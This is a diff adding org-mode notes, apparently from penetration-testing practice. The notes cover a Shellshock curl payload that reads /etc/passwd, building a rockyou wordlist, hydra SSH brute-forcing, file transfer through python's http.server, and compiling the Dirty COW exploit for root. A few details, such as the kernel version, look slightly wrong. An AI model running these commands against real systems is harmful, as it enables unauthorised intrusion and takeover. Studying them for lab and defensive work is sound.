@@ -1,0 +1,87 @@
+** cgi-bin RCE (shellshock)
+   A vulnerability rooted in bash, we can use send a custom packet to
+   our apache server and convince it's shell, most likely bash, to run
+   whatever we tell it to.
+
+   Two good papers on this:
+   * https://owasp.org/www-pdf-archive/Shellshock_-_Tudor_Enache.pdf
+   * https://www.exploit-db.com/docs/48112#:~:text=To%20exploit%20%22Shellshock%22%2C%20we,process%20and%20run%20the%20CGI.
+
+   Basically, we just confuse bash with random characters and then run
+   whatever we want. A packet we might use is something like the
+   following:
+
+   #+BEGIN_SRC bash
+     curl -H 'User-Agent: () { :; }; echo ; echo ; /bin/cat /etc/passwd' TARGET
+   #+END_SRC
+
+   This will ~cat~ out ~/etc/passwd~ for us in the return message. We
+   could get a shell here, but we can also do our enumeration here and
+   get a better shell later.
+** Wordlist generation with Rockyou
+   Password guessing doesn't have to be /too/ tedious. We have big
+   wordlists like ~rockyou~ for a reason, but we don't need to use the
+   whole thing. Consider the following for a user named ~samwise~:
+
+   #+BEGIN_SRC bash
+   cat /usr/sare/wordlists/rockyou.txt | grep samwise > passlist.txt
+   #+END_SRC
+
+   Basically, if the user has a password that includes their own name
+   and it is in rockyou, then, well, we got a possible word list for
+   us to pass to ~hydra~.
+** Hydra SSH bruteforce
+   Given that we have a wordlist to use, we can use ~hydra~ to do a
+   bruteforce of a number of services including ssh.
+
+   #+BEGIN_SRC bash
+   hydra -l WORDLIST -P LIST.txt TARGET -t 4 ssh
+   #+END_SRC
+
+   This will run a bruteforce attack on the given TARGET's ssh service
+   (given it's running default ports of course).
+** Python as a C2
+   Python has a cool little module called ~http.server~ that we can
+   utilize to transfer file from our own box to a target box, given
+   it's on the same network of course.
+
+   Within a directory that contains the files you want to transfer,
+   run the following:
+
+   #+BEGIN_SRC bash
+   python3 -m http.server
+   #+END_SRC
+
+   Presto, you have an HTTP server (running on port 8000 by
+   default). You can use this to then direct your target to download
+   files from your machine's IP and port. The files that you need will
+   be right at the root of the server. 
+** Linux Priv Escalation
+   Depending on the version of the kernel our target machine is
+   running, we can most likely find an exploit that does the
+   priveledge escalation for us. ~searchsploit~ or other exploit
+   search engines will help us here. ~searchsploit~ will be the
+   easiest.
+
+   #+BEGIN_SRC bash
+   searchsploit -m 40839
+   #+END_SRC
+
+   The above will download an exploit that we can compile for our
+   target machine (Linux Kernel 2.2.x). Since this kernel version is
+   so old, we will have to compile it with this kernel in mind. This
+   will involve either a VM with this kernel version, or, for the sake
+   of brevity, just compiling it on the target machine (not best
+   practice, but will work for now).
+
+   #+BEGIN_SRC bash
+   gcc 40839.c -o cow  -lpthread -lcrypt
+   #+END_SRC
+
+   This will compile the C exploit with GCC while linking the modules
+   ~pthread~ and ~crypt~. Once this is compiled, we can run it on the
+   target machine. This exploit will allow us to create a user with
+   root privileges by modifying the /etc/passwd file. Note that this
+   might break the machine if not done smoothly.
+
+   
